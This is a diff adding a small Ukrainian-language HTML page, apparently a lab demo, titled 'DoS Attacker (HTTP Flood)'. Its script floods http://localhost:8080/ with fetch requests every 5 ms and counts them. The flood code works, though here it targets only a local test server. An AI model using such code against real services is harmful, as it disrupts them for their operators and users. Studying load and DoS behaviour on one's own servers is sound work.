@@ -1,0 +1,63 @@
+<!DOCTYPE html>
+<html lang="uk">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>DoS Attacker (HTTP Flood)</title>
+    <style>
+        body { font-family: sans-serif; padding: 20px; background-color: #fce4e4; }
+        .btn { padding: 10px 20px; font-size: 16px; cursor: pointer; background: red; color: white; border: none; }
+        .btn-stop { background: grey; }
+        #log { margin-top: 20px; height: 300px; overflow-y: auto; background: #333; color: lime; padding: 10px; font-family: monospace; }
+    </style>
+</head>
+<body>
+    <h1>Атакуючий клієнт (HTTP Flood)</h1>
+    <p>Обережно! Цей скрипт створюватиме величезне навантаження на сервер.</p>
+    
+    <button class="btn" id="startBtn" onclick="startAttack()">🔥 Почати Атаку</button>
+    <button class="btn btn-stop" id="stopBtn" onclick="stopAttack()" disabled>⏹ Зупинити</button>
+    
+    <div>
+        <h3>Статистика:</h3>
+        <p>Запитів відправлено: <span id="reqCount">0</span></p>
+    </div>
+    
+    <div id="log"></div>
+
+    <script>
+        let intervalId;
+        let count = 0;
+        const reqCountEl = document.getElementById('reqCount');
+        const logEl = document.getElementById('log');
+
+        function addLog(msg) {
+            const div = document.createElement('div');
+            div.textContent = `[${new Date().toLocaleTimeString()}] ${msg}`;
+            logEl.prepend(div);
+        }
+
+        function startAttack() {
+            document.getElementById('startBtn').disabled = true;
+            document.getElementById('stopBtn').disabled = false;
+            addLog("Атака розпочата!");
+            
+            intervalId = setInterval(() => {
+                fetch("http://localhost:8080/", { mode: 'no-cors', cache: 'no-store' }).catch(e => {});
+                count++;
+                if (count % 100 === 0) {
+                    reqCountEl.textContent = count;
+                }
+            }, 5); // 5ms інтервал
+        }
+
+        function stopAttack() {
+            clearInterval(intervalId);
+            document.getElementById('startBtn').disabled = false;
+            document.getElementById('stopBtn').disabled = true;
+            addLog("Атака зупинена.");
+            reqCountEl.textContent = count;
+        }
+    </script>
+</body>
+</html>
